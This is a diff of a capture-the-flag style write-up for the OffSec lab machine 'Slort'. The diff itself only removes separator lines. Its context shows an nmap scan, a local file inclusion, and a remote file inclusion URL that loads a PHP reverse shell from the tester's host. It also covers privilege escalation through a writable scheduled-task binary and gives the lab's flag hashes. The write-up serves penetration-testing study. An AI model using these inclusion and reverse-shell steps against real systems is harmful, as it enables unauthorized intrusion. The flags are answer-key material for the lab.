@@ -2,18 +2,15 @@
 
 
 # Overview 
----
 - **Difficulty**: Intermediate
 - **Community Rating**: Intermediate
 - **Platform**: Windows
 - **Link**: https://portal.offsec.com/machine/slort-269/overview/details
 
 ## Resolution Summary 
----
 A Remote File Inclusion vulnerability on a web application running on port 8000 leads to a RCE on the target. Afterwards, weak permissions on a binary used to run a scheduled task as administrator allowed us to escalate our privileges to local administrator. 
 
 # Information Gathering 
----
 - To begin with, we performed an Nmap scan in order to reveal available services on the target. We found a web application running on port 8000:
 ```bash
 sudo nmap 192.168.144.53 -p- -vv
@@ -42,7 +39,6 @@ http://192.168.144.53:8080/site/index.php?page=main.php
 
 
 # Exploitation 
----
 - We tested for Local File Inclusion vulnerability and we were able to include the `C:\Windows\win.ini` file, allowing us to confirm the flaw: 
 ```bash
 http://192.168.144.53:8080/site/index.php?page=C:\Windows\win.ini
@@ -89,7 +85,6 @@ http://192.168.144.53:8080/site/index.php?page=http://192.168.45.219:443/php_rev
 
 
 # Privilege Escalation 
----
 - Once having a foothold on the target, we discovered a supposed scheduled task under `C:\Backup`: 
 ```powershell
 cd C:\Backup
@@ -147,7 +142,6 @@ cat C:\Users\rupert\Desktop\local.txt; cat C:\Users\administrator\Desktop\proof.
 
 
 # Trophy 
----
 **local.txt → `992ca0ca52b3090d1545597b63782e7f`**  
 
 **proof.txt → `eb0c363895535705d49a7989ef9da703`**
